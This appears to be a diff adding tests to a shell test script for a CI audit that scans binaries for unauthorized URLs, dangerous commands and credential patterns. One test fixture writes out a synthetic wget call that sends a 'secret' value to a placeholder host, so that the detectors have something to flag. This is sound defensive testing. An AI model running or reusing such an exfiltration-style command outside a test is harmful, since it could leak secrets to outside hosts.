@@ -130,6 +130,68 @@ URL_BLOCKED='BLOCKED: Unauthorized URL in binary:'
 COMMAND_BLOCKED='BLOCKED: Dangerous commands found in binary:'
 CREDENTIAL_BLOCKED='BLOCKED: Credential patterns found in binary:'
 AUDIT_PASSED='=== Binary string audit passed ==='
+
+# Run a known-good artifact with neither extraction tool available. A missing
+# scanner must stop the gate, even when all available bytes would pass.
+status=0
+PATH="$TMP/no-scanner-bin" "$BASH" "$SCRIPT" "$GOOD" > "$TMP/no-scanner.log" 2>&1 || status=$?
+if [[ "$status" -eq 1 ]] &&
+   grep -Fq 'FAIL: binary string audit requires strings or llvm-strings' "$TMP/no-scanner.log"; then
+    echo "PASS: missing string scanner fails the audit"
+    PASS=$((PASS + 1))
+else
+    echo "FAIL: missing string scanner did not fail the audit with a diagnostic"
+    cat "$TMP/no-scanner.log"
+    FAIL=$((FAIL + 1))
+fi
+
+# A flagged string can match multiple detectors. Their reports must identify
+# the findings without copying any matched text into the CI log.
+sentinel='SyntheticAuditValueNeverLog123'
+make_fixture "$TMP/no-log.bin" \
+    "wget https://audit-fixture.invalid/$sentinel?secret=$sentinel" \
+    "$sentinel$(printf '%0100d' 0)"
+status=0
+bash "$SCRIPT" "$TMP/no-log.bin" > "$TMP/no-log.txt" 2>&1 || status=$?
+if [[ "$status" -eq 1 ]] &&
+   grep -Fq "$URL_BLOCKED" "$TMP/no-log.txt" &&
+   grep -Fq "$COMMAND_BLOCKED" "$TMP/no-log.txt" &&
+   grep -Fq "$CREDENTIAL_BLOCKED" "$TMP/no-log.txt" &&
+   grep -Fq 'WARNING: Found 1 potential base64-encoded strings' "$TMP/no-log.txt" &&
+   ! grep -Fq "$sentinel" "$TMP/no-log.txt"; then
+    echo "PASS: findings are reported without disclosing matched text"
+    PASS=$((PASS + 1))
+else
+    echo "FAIL: finding was missing or matched text was disclosed"
+    FAIL=$((FAIL + 1))
+fi
+
+# Each detector must distinguish a grep error from a clean result.
+mkdir "$TMP/error-bin"
+cat > "$TMP/error-bin/grep" <<'SH'
+#!/usr/bin/env bash
+if [[ "$1" == "$FAIL_GREP_OPTION" ]]; then
+    exit 2
+fi
+exec "$REAL_GREP" "$@"
+SH
+chmod +x "$TMP/error-bin/grep"
+real_grep=$(command -v grep)
+make_fixture "$TMP/grep-error.bin" 'wget'
+for option in -oE -cE -wE -vE -iE; do
+    status=0
+    PATH="$TMP/error-bin:$PATH" FAIL_GREP_OPTION="$option" REAL_GREP="$real_grep" \
+        bash "$SCRIPT" "$TMP/grep-error.bin" > "$TMP/grep-error.log" 2>&1 || status=$?
+    if [[ "$status" -eq 2 ]] &&
+       grep -Fq 'FAIL: binary string detector could not complete' "$TMP/grep-error.log"; then
+        echo "PASS: grep $option error fails the audit"
+        PASS=$((PASS + 1))
+    else
+        echo "FAIL: grep $option error did not stop the audit"
+        FAIL=$((FAIL + 1))
+    fi
+done
+
 REFERENCES=(
     'https://web.dev/cross-origin-isolation-guide/'
     'https://code.visualstudio.com/docs/editor/codebasics#_multicursor-modifier).'
